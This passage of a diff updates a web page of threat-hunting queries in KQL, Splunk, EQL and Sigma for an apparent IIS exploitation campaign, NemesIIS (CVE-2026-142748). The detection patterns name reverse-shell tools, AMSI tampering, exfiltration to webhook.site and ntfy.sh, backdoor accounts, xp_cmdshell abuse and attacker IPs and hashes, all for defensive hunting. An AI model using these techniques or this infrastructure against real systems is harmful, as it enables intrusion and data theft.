+        or FolderPath matches regex @"(?i)\\inetpub\\wwwroot\\(health|svc_[a-z0-9]{6})\.aspx$"
         or (InitiatingProcessFileName in~ ("w3wp.exe", "certutil.exe") and FileName matches regex @"(?i)\.(aspx|ashx|asmx|config)$")
     | project Timestamp, DeviceName, Kind = "file", ActionType, Detail = FolderPath,
         InitiatingProcessFileName, InitiatingProcessCommandLine),
@@ -485,7 +546,8 @@ union
     | where Timestamp &gt; datetime(2026-11-25)
     | where RemoteIP in (iocIps) or RemoteUrl has_any (iocHosts) or ipv4_is_in_range(RemoteIP, "38.33.137.0/24")
         or RemotePort == 21053
-        or (RemotePort == 4999 and InitiatingProcessFileName in~ ("powershell.exe", "pwsh.exe", "sqlps.exe"))
+        or (RemotePort in (4999, 5999) and InitiatingProcessFileName in~ ("powershell.exe", "pwsh.exe", "sqlps.exe"))
+        or (RemoteUrl has_any ("webhook.site", "ntfy.sh") and InitiatingProcessFileName in~ ("w3wp.exe", "cmd.exe", "powershell.exe", "pwsh.exe", "curl.exe"))
         or (RemoteIPType == "Public" and (InitiatingProcessFileName =~ "werfault.exe" or InitiatingProcessCommandLine has "-k wksvc")
             and not(RemoteUrl has_any ("microsoft.com", "windows.com")))
         or (RemoteIP == "169.254.169.254" and InitiatingProcessFileName in~ ("w3wp.exe", "cmd.exe", "powershell.exe", "pwsh.exe", "curl.exe"))
@@ -505,6 +567,20 @@ union
 | where (RegistryValueName =~ "WinComponent" and RegistryKey has @"\CurrentVersion\Run")
     or (RegistryKey has @"\Windows Defender\Exclusions\Paths" and RegistryValueName has @"ProgramData\netsvc")
 | project Timestamp, DeviceName, ActionType, RegistryKey, RegistryValueName, RegistryValueData,
+    InitiatingProcessFileName, InitiatingProcessCommandLine</code></pre>
+    <p>Lateral movement to SQL Server (Bitdefender): the database engine starting shells. Some administrators use <code>xp_cmdshell</code> on purpose, so check who normally does. Run it across your SQL Servers, not just IIS:</p>
+    <pre class="code"><code>DeviceProcessEvents
+| where Timestamp &gt; datetime(2026-12-08)
+| where InitiatingProcessFileName =~ "sqlservr.exe"
+| where FileName in~ ("cmd.exe", "powershell.exe", "pwsh.exe", "whoami.exe", "certutil.exe", "curl.exe", "net.exe", "net1.exe")
+| project Timestamp, DeviceName, AccountName, FileName, ProcessCommandLine, InitiatingProcessAccountName
+| order by Timestamp asc</code></pre>
+    <p>Arctic Wolf's backdoor account name. Any local account created on an IIS server since 8 December deserves a look; this one catches the published name:</p>
+    <pre class="code"><code>DeviceEvents
+| where Timestamp &gt; datetime(2026-12-08)
+| where ActionType == "UserAccountCreated"
+| where AccountName startswith "svc_iis" or tostring(AdditionalFields) contains "svc_iis"
+| project Timestamp, DeviceName, AccountName, AccountDomain, AdditionalFields,
     InitiatingProcessFileName, InitiatingProcessCommandLine</code></pre>
     <p>Alerts Microsoft lists for CVE-2026-105519 (its 10 December guidance), with the device each fired on. They're generic web-server alerts, so they'll catch NemesIIS too:</p>
     <pre class="code"><code>let titles = dynamic(["IIS worker process loaded suspicious .NET assembly", "Possible IIS compromise",
@@ -533,6 +609,8 @@ AlertInfo
     Uri matches regex @"/:(\x{201D}|%E2%80%9D|%e2%80%9d),1\)", "exploit path start",
     Uri matches regex @"(?i)/o_[a-z0-9]{6}\.txt", "read-back of an o_ output file",
     Uri matches regex @"(?i)%EF%BC%82|%E2%80%A9|\x{FF02}|\x{2029}", "full-width quote or paragraph separator",
+    Uri matches regex @"(?i)/(nemesiis-probe\.aspx|NonexistantProbe\.aspx\.js|Probe\.ashx|iisstart\.htm\.js)", "probe path (Arctic Wolf)",
+    Uri matches regex @"(?i)/(ant|resp1a2b3|nms_k7p)\.aspx|/(r399db|n1407d89c)\.txt", "web shell or output file (Arctic Wolf): review",
     strlen(csUriStem) &gt;= 250 and csUriStem matches regex @"/\.{3,}/", "long path with ... segments: review",
     csUriStem matches regex @"/\([A-Z]\([^)/]*\)\)/", "cookieless session token: review",
     "")
@@ -565,16 +643,24 @@ W3CIISLog
 | where EventLog == "Microsoft-Windows-PowerShell/Operational" and EventID == 4104
 | where RenderedDescription has_any ("Wmdrb", "AmsiUtils", "amsiInitFailed", "AmsiScanBuffer", "Invoke-ConPtyShell")
     or RenderedDescription contains "&lt;# Validate cluster"
-    or RenderedDescription has_any ("ARTEX-P5-", "avkiller", "WinWatchdog", "45.86.68.64", "nemesiis2026", "EdgeComponentStaging")
+    or RenderedDescription has_any ("ARTEX-P5-", "avkiller", "WinWatchdog", "45.86.68.64", "nemesiis2026", "EdgeComponentStaging", "GodPotato")
 | extend Match = case(
     RenderedDescription has_any ("ARTEX-P5-", "avkiller", "WinWatchdog"), "security-tool killer and persistence (Field Effect)",
     RenderedDescription has_any ("45.86.68.64", "nemesiis2026"), "script download (Field Effect)",
     RenderedDescription has "EdgeComponentStaging", "Python implant (Huntress)",
+    RenderedDescription has "GodPotato", "GodPotato loaded in memory (Bitdefender, Huntress)",
     RenderedDescription has "Wmdrb", "stager script name (Bitdefender, Rapid7)",
     RenderedDescription has "Invoke-ConPtyShell", "interactive reverse shell (Huntress)",
     RenderedDescription contains "&lt;# Validate cluster", "the stager's opening comment: failover-cluster admin scripts can match",
     "AMSI tampering")
 | project TimeGenerated, Computer, Match, RenderedDescription
+| order by TimeGenerated asc</code></pre>
+    <p>On SQL Servers that collect the Application log: event 15457, logged when a configuration option changes, for <code>xp_cmdshell</code> being turned on (Bitdefender's lateral movement):</p>
+    <pre class="code"><code>Event
+| where TimeGenerated &gt; datetime(2026-12-08)
+| where EventLog == "Application" and EventID == 15457 and Source startswith "MSSQL"
+| where RenderedDescription has "xp_cmdshell"
+| project TimeGenerated, Computer, Source, RenderedDescription
 | order by TimeGenerated asc</code></pre>
     <p>The beacon on the wire. Its user agent is a 2010 Firefox on Windows XP and its paths follow one pattern, so proxy and firewall logs can catch it from any machine, not just IIS servers. For logs in <code>CommonSecurityLog</code> (most firewalls and proxies that send CEF):</p>
     <pre class="code"><code>CommonSecurityLog
@@ -583,7 +669,8 @@ W3CIISLog
     or RequestURL matches regex @"/Swagger/[A-Za-z]+/ver2/[^/]+/cloud/[A-Za-z0-9]+"
     or ipv4_is_in_range(DestinationIP, "38.33.137.0/24")
     or DestinationIP in ("38.33.129.162", "38.33.135.99", "212.83.162.37", "149.104.111.71", "129.226.91.205", "38.102.85.181", "45.39.198.18",
-        "179.43.175.22", "45.248.9.172", "45.86.68.64", "134.255.225.217", "38.242.137.130", "180.71.194.241", "59.96.60.100", "104.243.43.115", "149.56.17.168", "132.243.175.158")
+        "179.43.175.22", "45.248.9.172", "45.86.68.64", "134.255.225.217", "38.242.137.130", "180.71.194.241", "59.96.60.100", "104.243.43.115", "149.56.17.168", "132.243.175.158",
+        "130.94.109.54", "149.104.83.63", "154.66.106.155", "130.12.182.25", "91.92.43.233", "104.223.123.137")
     or RequestURL has_any ("45-39-198-18.sslip.io", "179.43.175.22.nip.io", "888317.xyz", "f1push-eino.workers.dev", "pub-9156483da38d45109355f96a7ae12cc1.r2.dev", "filebin.net/nemesiis2026")
 | project TimeGenerated, DeviceVendor, DeviceProduct, SourceIP, DestinationIP, DestinationPort,
     RequestURL, RequestClientApplication
@@ -601,7 +688,7 @@ W3CIISLog
 | eval child=mvindex(split(image, "\\"), -1)
 | where in(child, "cmd.exe", "powershell.exe", "pwsh.exe", "whoami.exe", "hostname.exe", "ipconfig.exe",
     "tasklist.exe", "netstat.exe", "net.exe", "net1.exe", "route.exe", "certutil.exe", "findstr.exe", "vbc.exe",
-    "sqlps.exe", "reg.exe", "netsh.exe", "curl.exe", "schtasks.exe", "systeminfo.exe", "arp.exe")
+    "sqlps.exe", "reg.exe", "netsh.exe", "curl.exe", "schtasks.exe", "systeminfo.exe", "arp.exe", "mshta.exe")
 | eval finding=case(child=="vbc.exe", "compile (Huntress saw two per exploit request)",
     match(cmd, "ENDNMSS|NEMESIIS-END|NEMESIIS-CMD|__NEMESIIS_DONE__|@@[0-9a-fA-F]{10}:[0-9]+:[BE]@@"), "NemesIIS tooling markers (Field Effect, Sophos)",
     match(cmd, "(?i)ARTEX-P5-|WinWatchdog|WinComponent|avkiller"), "security-tool killer and persistence (Field Effect)",
@@ -615,6 +702,11 @@ W3CIISLog
     match(cmd, "(?i)Invoke-ConPtyShell"), "interactive reverse shell (Huntress)",
     match(cmd, "(?i)TEMP.KB[0-9]+[.]tmp"), "output file dressed up as an update (Huntress)",
     match(cmd, "169[.]254[.]169[.]254"), "cloud metadata request (Huntress)",
+    match(cmd, "(?i)NEMESIISr1vuo|webhook[.]site|ntfy[.]sh|mjPPoTab|wiLpaAn7|r399db[.]txt|n1407d89c[.]txt|/sb[.]bat"), "markers, drops or data sent out (Arctic Wolf)",
+    match(cmd, "(?i)net1?([.]exe)? +user +svc_iis"), "backdoor account (Arctic Wolf, Bitdefender)",
+    match(cmd, "(?i)MARKEROK|msftconnecttest[.]com|echo M[0-9]{10}k|cve[.]exe_[0-9]+[.]b64|WinHost.winhost[.]exe|Users.Public.(updater[.]exe|client[.]exe|ws[.]b64|pot[.]ps1)|Temp.b[.]dat|[{]0[}][{]0[}][0-9.]+[{]0[}].*[[]char[]]47"), "newer stagers, markers and drops (Bitdefender, Kaseya)",
+    match(cmd, "(?i)appsettings[^ ]*[.]json|DefaultAppPool[.]config|MailEnable"), "settings file theft (Bitdefender)",
+    child=="mshta.exe", "mshta fetching a remote HTA (Bitdefender)",
     match(cmd, "NEMESIIS-RCE"), "one-request check",
     match(cmd, "(?i)TEMP.o_[a-z0-9]{6}[.]txt"), "run-and-read-back loader",
     match(cmd, "set /a [0-9]{8}-1"), "arithmetic check",
@@ -625,20 +717,25 @@ W3CIISLog
     true(), "w3wp.exe child: review")
 | stats count, min(_time) as first, max(_time) as last, values(cmd) as commands by host, child, finding
 | convert ctime(first) ctime(last)</code></pre>
-    <p>Sysmon network (3), file (11) and pipe (17, 18) events for the payload servers, the Cobalt Strike port, and the ransomware's file names:</p>
+    <p>Sysmon network (3), file (11) and pipe (17, 18) events for the payload servers, the Cobalt Strike port, the ransomware's file names, and Arctic Wolf's compile footprint and files:</p>
     <pre class="code"><code>index=* sourcetype="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
     (EventCode=3 OR EventCode=11 OR EventCode=17 OR EventCode=18) earliest="11/25/2026:00:00:00"
 | eval image=lower(Image)
 | eval finding=case(
     EventCode=3 AND cidrmatch("38.33.137.0/24", DestinationIp), "campaign range 38.33.137.0/24 (Bitdefender, Rapid7)",
     EventCode=3 AND in(DestinationIp, "212.83.162.37", "149.104.111.71", "38.33.129.162", "38.33.135.99", "129.226.91.205", "38.102.85.181", "45.39.198.18",
-        "179.43.175.22", "45.248.9.172", "45.86.68.64", "134.255.225.217", "38.242.137.130", "180.71.194.241", "59.96.60.100", "104.243.43.115", "149.56.17.168", "132.243.175.158"), "payload, shell, miner or beacon server",
+        "179.43.175.22", "45.248.9.172", "45.86.68.64", "134.255.225.217", "38.242.137.130", "180.71.194.241", "59.96.60.100", "104.243.43.115", "149.56.17.168", "132.243.175.158",
+        "130.94.109.54", "149.104.83.63", "154.66.106.155", "130.12.182.25", "91.92.43.233", "104.223.123.137"), "payload, shell, miner or beacon server",
     EventCode=11 AND match(TargetFilename, "(?i)\\\\(_vti_[0-9a-f]{6}|w[0-9a-f]{8})[.]aspx$"), "web shell file name (Huntress, Field Effect)",
     EventCode=11 AND match(TargetFilename, "(?i)\\\\(winsvc[.]exe|WinComponent[.]lnk|MicrosoftEdgeUpdate[.]cmd|[0-9a-f]{8}_svc[.]cmd|AGHelper_x64[.]exe|m15[.]dll|netsvc[.]exe|iis2[.]exe|nmx_[0-9a-f]{8}[.]txt)$|EdgeComponentStaging"), "persistence or payload file (Field Effect, Huntress)",
     EventCode=11 AND match(TargetFilename, "(?i)\\\\Windows\\\\Temp\\\\(svc[.]exe|p[.]ps1|s[.]b64|hdbnljaf)"), "Field Effect: payload or output in Temp",
     EventCode=3 AND DestinationIp="169.254.169.254" AND match(image, "(w3wp|cmd|powershell|pwsh|curl)[.]exe$"), "cloud metadata request (Huntress): baseline first",
     EventCode=11 AND match(TargetFilename, "(?i)\\\\Windows\\\\Temp\\\\(KB[0-9]+[.]tmp|svchost[.]exe|nm-helper[.]exe)$"), "Huntress: output file or cryptominer in Temp",
     EventCode=3 AND DestinationPort=21053, "Cobalt Strike port 21053",
+    EventCode=11 AND match(image, "w3wp[.]exe$") AND match(TargetFilename, "(?i)\\\\App_Web_[^\\\\]*[.]vb$"), "w3wp.exe writing App_Web_*.vb: compile (Arctic Wolf); VB.NET sites do this too",
+    EventCode=11 AND match(TargetFilename, "(?i)\\\\ProgramData\\\\pwsh[.]exe$|\\\\Windows\\\\Temp\\\\[.]X83d322-u$|\\\\(mjPPoTab|wiLpaAn7)\\\\svchost[.]exe$|\\\\inetpub\\\\wwwroot\\\\r399db[.]txt$|\\\\(ant|resp1a2b3|nms_k7p)[.]aspx$|\\\\n1407d89c[.]txt$"), "payload, output or web shell file (Arctic Wolf)",
+    EventCode=3 AND DestinationPort=5999 AND match(image, "(powershell|pwsh|sqlps)[.]exe$"), "PowerShell to port 5999 (Arctic Wolf)",
+    EventCode=3 AND match(DestinationHostname, "(?i)(^|[.])(webhook[.]site|ntfy[.]sh)$") AND match(image, "(w3wp|cmd|powershell|pwsh|curl)[.]exe$"), "IIS worker or shell calling webhook.site or ntfy.sh (Arctic Wolf)",
     EventCode=3 AND DestinationPort=4999 AND match(image, "(powershell|pwsh|sqlps)[.]exe$"), "PowerShell to port 4999 (Bitdefender)",
     EventCode=11 AND match(TargetFilename, "(?i)\\\\System32\\\\svchost[.][a-z0-9]{5}[.]exe$"), "Mallox file name (Bitdefender)",
     EventCode=11 AND match(TargetFilename, "(?i)\\\\Users\\\\Public\\\\nvm[.]exe$|\\\\ProgramData\\\\b[.]bat$"), "dropper or batch file (Bitdefender)",
@@ -656,18 +753,23 @@ W3CIISLog
     match(sb, "ARTEX-P5-|avkiller|WinWatchdog"), "security-tool killer and persistence (Field Effect)",
     match(sb, "45[.]86[.]68[.]64|nemesiis2026"), "script download (Field Effect)",
     match(sb, "EdgeComponentStaging"), "Python implant (Huntress)",
+    match(sb, "GodPotato"), "GodPotato loaded in memory (Bitdefender, Huntress)",
     match(sb, "(?i)AmsiUtils|amsiInitFailed|AmsiScanBuffer"), "AMSI tampering")
 | where isnotnull(finding)
 | stats count, min(_time) as first, max(_time) as last by host, finding
 | convert ctime(first) ctime(last)</code></pre>
     <p>The beacon in proxy and firewall logs, from any machine. This searches raw text, so narrow <code>index=*</code> to your proxy and firewall indexes:</p>
     <pre class="code"><code>index=* earliest="11/25/2026:00:00:00" ("Firefox/3.6" OR "Swagger" OR "38.33.137" OR "38.33.129.162" OR "38.33.135.99" OR "129.226.91.205" OR "38.102.85.181" OR "45.39.198.18" OR "sslip"
-    OR "179.43.175.22" OR "45.248.9.172" OR "45.86.68.64" OR "134.255.225.217" OR "38.242.137.130" OR "180.71.194.241" OR "59.96.60.100" OR "104.243.43.115" OR "149.56.17.168" OR "132.243.175.158" OR "888317.xyz" OR "nip.io" OR "f1push-eino" OR "nemesiis2026")
-| regex _raw="rv:1\.9\.2\) Gecko/20100115 Firefox/3\.6|/Swagger/[A-Za-z]+/ver2/[^/ ]+/cloud/[A-Za-z0-9]+|\b38\.33\.(137\.\d{1,3}|129\.162|135\.99)\b|\b(129\.226\.91\.205|38\.102\.85\.181|45\.39\.198\.18|179\.43\.175\.22|45\.248\.9\.172|45\.86\.68\.64|134\.255\.225\.217|38\.242\.137\.130|180\.71\.194\.241|59\.96\.60\.100|104\.243\.43\.115|149\.56\.17\.168|132\.243\.175\.158)\b|45-39-198-18\.sslip\.io|888317\.xyz|179\.43\.175\.22\.nip\.io|f1push-eino\.workers\.dev|filebin\.net/nemesiis2026"
+    OR "179.43.175.22" OR "45.248.9.172" OR "45.86.68.64" OR "134.255.225.217" OR "38.242.137.130" OR "180.71.194.241" OR "59.96.60.100" OR "104.243.43.115" OR "149.56.17.168" OR "132.243.175.158" OR "130.94.109.54" OR "149.104.83.63" OR "154.66.106.155" OR "130.12.182.25" OR "91.92.43.233" OR "104.223.123.137" OR "888317.xyz" OR "nip.io" OR "f1push-eino" OR "nemesiis2026")
+| regex _raw="rv:1\.9\.2\) Gecko/20100115 Firefox/3\.6|/Swagger/[A-Za-z]+/ver2/[^/ ]+/cloud/[A-Za-z0-9]+|\b38\.33\.(137\.\d{1,3}|129\.162|135\.99)\b|\b(129\.226\.91\.205|38\.102\.85\.181|45\.39\.198\.18|179\.43\.175\.22|45\.248\.9\.172|45\.86\.68\.64|134\.255\.225\.217|38\.242\.137\.130|180\.71\.194\.241|59\.96\.60\.100|104\.243\.43\.115|149\.56\.17\.168|132\.243\.175\.158|130\.94\.109\.54|149\.104\.83\.63|154\.66\.106\.155|130\.12\.182\.25|91\.92\.43\.233|104\.223\.123\.137)\b|45-39-198-18\.sslip\.io|888317\.xyz|179\.43\.175\.22\.nip\.io|f1push-eino\.workers\.dev|filebin\.net/nemesiis2026"
 | stats count, min(_time) as first, max(_time) as last by index, sourcetype, host
 | convert ctime(first) ctime(last)</code></pre>
     <p>Event 4663, for Field Effect's detection (set up the auditing first, <a href="#hunt-4663">as above</a>). Field names for this event vary between add-ons, so this matches the raw text:</p>
     <pre class="code"><code>index=* EventCode=4663 "w3wp.exe" "aspnet_webadmin" "default.aspx" earliest="12/08/2026:00:00:00"
+| stats count, min(_time) as first, max(_time) as last by host
+| convert ctime(first) ctime(last)</code></pre>
+    <p>Event 15457 on SQL Servers, for <code>xp_cmdshell</code> being turned on (Bitdefender):</p>
+    <pre class="code"><code>index=* EventCode=15457 "xp_cmdshell" earliest="12/08/2026:00:00:00"
 | stats count, min(_time) as first, max(_time) as last by host
 | convert ctime(first) ctime(last)</code></pre>
     <p>IIS logs, with the Splunk Add-on for Microsoft IIS's field names:</p>
@@ -680,6 +782,8 @@ W3CIISLog
     match(uri, "/:(”|%E2%80%9D|%e2%80%9d),1[)]"), "exploit path start",
     match(uri, "(?i)/o_[a-z0-9]{6}[.]txt"), "read-back of an o_ output file",
     match(uri, "(?i)%EF%BC%82|%E2%80%A9|＂"), "full-width quote or paragraph separator",
+    match(uri, "(?i)/(nemesiis-probe[.]aspx|NonexistantProbe[.]aspx[.]js|Probe[.]ashx|iisstart[.]htm[.]js)"), "probe path (Arctic Wolf)",
+    match(uri, "(?i)/(ant|resp1a2b3|nms_k7p)[.]aspx|/(r399db|n1407d89c)[.]txt"), "web shell or output file (Arctic Wolf): review",
     match(uri, "/[(][A-Z][(][^)/]*[)][)]/"), "cookieless session token: review")
 | where isnotnull(finding)
 | stats count, values(sc_status) as statuses, min(_time) as first, max(_time) as last by host, s_sitename, c_ip, finding
@@ -691,7 +795,7 @@ W3CIISLog
   process.parent.name : "w3wp.exe" and
   process.name : ("cmd.exe", "powershell.exe", "pwsh.exe", "whoami.exe", "hostname.exe", "ipconfig.exe",
                   "tasklist.exe", "netstat.exe", "net.exe", "net1.exe", "route.exe", "certutil.exe", "findstr.exe",
-                  "sqlps.exe", "reg.exe", "netsh.exe", "curl.exe", "schtasks.exe", "systeminfo.exe", "arp.exe")</code></pre>
+                  "sqlps.exe", "reg.exe", "netsh.exe", "curl.exe", "schtasks.exe", "systeminfo.exe", "arp.exe", "mshta.exe")</code></pre>
     <p>The published command lines, from the worker or a shell it started:</p>
     <pre class="code"><code>process where host.os.type == "windows" and event.type == "start" and
   process.parent.name : ("w3wp.exe", "cmd.exe", "powershell.exe") and
@@ -705,36 +809,51 @@ W3CIISLog
                           "*ENDNMSS*", "*NEMESIIS-END*", "*NEMESIIS-CMD*", "*__NEMESIIS_DONE__*", "*ARTEX-P5-*",
                           "*WinWatchdog*", "*WinComponent*", "*avkiller*", "*45.86.68.64*", "*45.248.9.172*", "*179.43.175.22*",
                           "*filebin.net*", "*certutil*-decode*", "*certutil*-urlcache*", "*set /p=*", "*physicalPath*",
-                          "*wlan show profiles*", "*/domain*")</code></pre>
+                          "*wlan show profiles*", "*/domain*", "*NEMESIISr1vuo*", "*webhook.site*", "*ntfy.sh*",
+                          "*\\mjPPoTab\\*", "*\\wiLpaAn7\\*", "*r399db.txt*", "*n1407d89c.txt*", "*user svc_iis*",
+                          "*MARKEROK*", "*msftconnecttest.com*", "*cve.exe_*.b64*", "*\\WinHost\\winhost.exe*",
+                          "*\\Users\\Public\\updater.exe*", "*\\Users\\Public\\client.exe*", "*\\Users\\Public\\ws.b64*",
+                          "*\\Users\\Public\\pot.ps1*", "*\\Temp\\b.dat*", "*[char]47*", "*appsettings*.json*", "*DefaultAppPool.config*")</code></pre>
     <p>The payload servers, the Cobalt Strike port, and the reports' files and hashes. <code>w????????.aspx</code> also matches ordinary nine-letter page names, so review those hits by hand:</p>
     <pre class="code"><code>any where host.os.type == "windows" and (
   (event.category == "network" and
      (cidrMatch(destination.ip, "38.33.137.0/24", "212.83.162.37/32", "149.104.111.71/32", "38.33.129.162/32", "38.33.135.99/32",
                   "129.226.91.205/32", "38.102.85.181/32", "45.39.198.18/32",
-                  "179.43.175.22/32", "45.248.9.172/32", "45.86.68.64/32", "134.255.225.217/32", "38.242.137.130/32", "180.71.194.241/32", "59.96.60.100/32", "104.243.43.115/32", "149.56.17.168/32", "132.243.175.158/32") or
-      destination.port == 21053)) or
+                  "179.43.175.22/32", "45.248.9.172/32", "45.86.68.64/32", "134.255.225.217/32", "38.242.137.130/32", "180.71.194.241/32", "59.96.60.100/32", "104.243.43.115/32", "149.56.17.168/32", "132.243.175.158/32",
+                  "130.94.109.54/32", "149.104.83.63/32", "154.66.106.155/32", "130.12.182.25/32", "91.92.43.233/32", "104.223.123.137/32") or
+      destination.port == 21053 or
+      (destination.port in (4999, 5999) and process.name : ("powershell.exe", "pwsh.exe", "sqlps.exe")))) or
   (event.category == "file" and
      (file.path like~ ("?:\\Windows\\System32\\svchost.?????.exe", "?:\\Users\\Public\\nvm.exe", "?:\\ProgramData\\b.bat",
                        "?:\\Windows\\Temp\\KB*.tmp", "?:\\Windows\\Temp\\svchost.exe", "?:\\Windows\\Temp\\nm-helper.exe",
                        "*\\_vti_??????.aspx", "*\\w????????.aspx", "?:\\Windows\\Temp\\svc.exe", "?:\\Windows\\Temp\\p.ps1",
                        "?:\\Windows\\Temp\\s.b64", "?:\\ProgramData\\winsvc.exe", "*\\WinComponent.lnk", "*\\MicrosoftEdgeUpdate.cmd",
                        "*\\????????_svc.cmd", "?:\\Users\\Public\\AGHelper_x64.exe", "*\\m15.dll", "*\\netsvc.exe",
-                       "*\\EdgeComponentStaging\\*") or
+                       "*\\EdgeComponentStaging\\*", "?:\\ProgramData\\pwsh.exe", "?:\\Windows\\Temp\\.X83d322-u",
+                       "*\\mjPPoTab\\svchost.exe", "*\\wiLpaAn7\\svchost.exe", "?:\\inetpub\\wwwroot\\r399db.txt",
+                       "*\\ant.aspx", "*\\resp1a2b3.aspx", "*\\nms_k7p.aspx", "*\\n1407d89c.txt", "?:\\Windows\\Temp\\b.dat",
+                       "?:\\ProgramData\\WinHost\\winhost.exe", "?:\\Users\\Public\\updater.exe", "?:\\Users\\Public\\client.exe",
+                       "?:\\Users\\Public\\ws.b64", "?:\\Users\\Public\\pot.ps1", "*\\cve.exe_*.b64",
+                       "?:\\inetpub\\wwwroot\\health.aspx", "?:\\inetpub\\wwwroot\\svc_??????.aspx") or
       file.hash.sha256 in ("0c1abd84493b0f6b8599c643fdfa448c3f48b50035f2df16e09f4d1f803e39b7", "56813d5b3e613d332cb471b1a777c111a87cb16bfa568a23b639f7bc16b17666",
     "f004643fe2538eae4051661e0a567498d46c81c934bf0e0a8ea2ed454e39cc41", "848b00a1917641c94c516f7df6f76cd15430067227fdcb8dbefb75645c8f2259", "64e12790ce9c2034a88f5ab07bbce5ff7f44a0709e06b908a52df239b0ab8cdb", "a976f0d51770b827dc18a34203d5553d09c95834183e8a614b648ce5f8963e01",
-    "0d3f761873a729132988c52770e8aa379724e582bf37fc917c07e05bed1a7fa3", "1a7e72ba208a6bf250530ff5b7796fda7aa23fb7db9ddcde0f894675b48529c0", "1e2d3265e4b6eb47f79a5b0aa7c81e809aece78f302b328054dce44be4e11e96", "29034afdc04c9ba19b0c14c4f62ac3adecebd161366f4dcb511f170b47bc4faa", "30f1d6969e87afd2412be26dcd1bf2327345a76f718c40bddd5691f6123d28a2", "3759c83512fb5e5012177285393a5ddcc3b221ca426373da997d5dd7dc029adb", "5ca0e85ccae777ee3e0ffcf3588bc7fe03229753f4e9e49331426ef7a28c1257", "7ae476e5512cfc5a1b8e43047ffd4e9d04b0e5d4ba80db5e1c0f3c99f655ebfe", "904f2ba6d5a4d7d1987170f87d21b6d8c2cb32dc17bb2a3576e168ea2fd6dbb9", "90a17fd47fe1042cd86ae32fba8d9a5ccdef6162578d9c384fe534112700fb64", "92e0ef107b8f1091b57d552075417d246cb2ece5abef48c85da58d63c4bb7bbd", "99d8cac47b4375cc521d625fdbb3ef80dd735fb0b698c79b5d43dac1fb974820", "9a8e9d587b570d4074f1c8317b163aa8d0c566efd88f294d9d85bc7776352a28", "9b37d451a5ff56a337a5398713326e98b07f70c672e3a1fd642dfc68a016d97b", "a07b4c8cb8c9703ea2a93e02f8e37c18b2c1ded8a01c35061abc8aafd6749636", "a50d9954c0a50e5804065a8165b18571048160200249766bfa2f75d03c8cb6d0")))
+    "0d3f761873a729132988c52770e8aa379724e582bf37fc917c07e05bed1a7fa3", "1a7e72ba208a6bf250530ff5b7796fda7aa23fb7db9ddcde0f894675b48529c0", "1e2d3265e4b6eb47f79a5b0aa7c81e809aece78f302b328054dce44be4e11e96", "29034afdc04c9ba19b0c14c4f62ac3adecebd161366f4dcb511f170b47bc4faa", "30f1d6969e87afd2412be26dcd1bf2327345a76f718c40bddd5691f6123d28a2", "3759c83512fb5e5012177285393a5ddcc3b221ca426373da997d5dd7dc029adb", "5ca0e85ccae777ee3e0ffcf3588bc7fe03229753f4e9e49331426ef7a28c1257", "7ae476e5512cfc5a1b8e43047ffd4e9d04b0e5d4ba80db5e1c0f3c99f655ebfe", "904f2ba6d5a4d7d1987170f87d21b6d8c2cb32dc17bb2a3576e168ea2fd6dbb9", "90a17fd47fe1042cd86ae32fba8d9a5ccdef6162578d9c384fe534112700fb64", "92e0ef107b8f1091b57d552075417d246cb2ece5abef48c85da58d63c4bb7bbd", "99d8cac47b4375cc521d625fdbb3ef80dd735fb0b698c79b5d43dac1fb974820", "9a8e9d587b570d4074f1c8317b163aa8d0c566efd88f294d9d85bc7776352a28", "9b37d451a5ff56a337a5398713326e98b07f70c672e3a1fd642dfc68a016d97b", "a07b4c8cb8c9703ea2a93e02f8e37c18b2c1ded8a01c35061abc8aafd6749636", "a50d9954c0a50e5804065a8165b18571048160200249766bfa2f75d03c8cb6d0", "bfb26c32a47b6ddd438b9073067353a3b7dc8083402e7cb5b2330ff89fde023d")))
 )</code></pre>
 
+    <p>The compiler footprint (Huntress, Arctic Wolf). Sites written in VB.NET do this too, so baseline first:</p>
+    <pre class="code"><code>any where host.os.type == "windows" and (
+  (event.category == "file" and event.type == "creation" and process.name : "w3wp.exe" and file.name : "App_Web_*.vb") or
+  (event.category == "process" and event.type == "start" and process.parent.name : "w3wp.exe" and process.name : "vbc.exe"))</code></pre>
     <p>The stager from any parent, for SQL Servers too, and PowerShell script blocks (4104, from Winlogbeat):</p>
     <pre class="code"><code>process where host.os.type == "windows" and event.type == "start" and
   process.command_line : ("*Wmdrb*", "*-OutPutFormat Text -Encod*", "*PAAjACAAVgBhAGwAaQBkAGEAdABlACAAYwBsAHUAcwB0AGUAcgAg*")</code></pre>
     <pre class="code"><code>any where event.code == "4104" and
   powershell.file.script_block_text : ("*Wmdrb*", "&lt;# Validate cluster*", "*AmsiUtils*", "*amsiInitFailed*", "*AmsiScanBuffer*",
                                        "*Invoke-ConPtyShell*", "*ARTEX-P5-*", "*avkiller*", "*WinWatchdog*", "*45.86.68.64*",
-                                       "*nemesiis2026*", "*EdgeComponentStaging*")</code></pre>
+                                       "*nemesiis2026*", "*EdgeComponentStaging*", "*GodPotato*")</code></pre>
 
     <h3 id="hunt-sigma">Sigma (for everything else)</h3>
-    <p>Sigma rules convert to most SIEM and EDR query languages, including CrowdStrike, SentinelOne, QRadar and Chronicle, with <a href="https://github.com/SigmaHQ/sigma-cli">sigma-cli</a>. Seven rules, separated by <code>---</code>: process starts, command lines and payloads, network connections, the spooler pipe, PowerShell script blocks, web shell and persistence files, and registry persistence.</p>
+    <p>Sigma rules convert to most SIEM and EDR query languages, including CrowdStrike, SentinelOne, QRadar and Chronicle, with <a href="https://github.com/SigmaHQ/sigma-cli">sigma-cli</a>. Eight rules, separated by <code>---</code>: process starts, command lines and payloads, network connections, the spooler pipe, PowerShell script blocks, web shell and persistence files, registry persistence, and the IIS worker compiling VB.NET source.</p>
     <pre class="code"><code>title: IIS Worker Process Starts a Shell or Discovery Tool (NemesIIS, CVE-2026-142748)
 id: 00b4f0e2-fcc1-4af4-8765-1d8000dae67e
 status: experimental
@@ -773,6 +892,7 @@ detection:
       - '\route.exe'
       - '\certutil.exe'
       - '\sqlps.exe'
+      - '\mshta.exe'
   condition: selection_parent and selection_child
 falsepositives:
   - Web applications that run commands by design (some Exchange, SharePoint and in-house apps). Baseline first.
@@ -781,12 +901,13 @@ level: high
 title: NemesIIS Exploitation Command Lines and Payloads (CVE-2026-142748)
 id: 600be5b7-b6eb-4fcb-b5da-b26319972864
 status: experimental
-description: Command lines and payload file names from NemesIIS (CVE-2026-142748) exploitation in December 2026, published by Huntress, Field Effect (with Sophos's markers), Bitdefender and Rapid7 or seen first-hand by the zevaryx cybersec hub.
